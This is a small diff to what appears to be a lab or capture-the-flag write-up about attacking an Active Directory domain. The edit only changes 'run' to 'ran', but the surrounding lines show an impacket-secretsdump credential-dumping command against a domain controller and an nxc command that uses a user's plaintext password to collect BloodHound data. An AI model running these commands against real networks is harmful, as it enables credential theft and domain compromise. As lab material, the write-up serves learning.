@@ -943,7 +943,7 @@ impacket-secretsdump 'shadow.gate/dc01$@10.1.25.167' -hashes <REDACTED>
 
 ## Extra Part
 
-* I run `nxc` to get `bloodhound` data with the creds of `jtrueblood`
+* I ran `nxc` to get `bloodhound` data with the creds of `jtrueblood`
 
 ```
 nxc ldap 10.1.25.167 -u jtrueblood -p blood_brothers --bloodhound -c all -d shadow.gate --dns-server 10.1.25.167
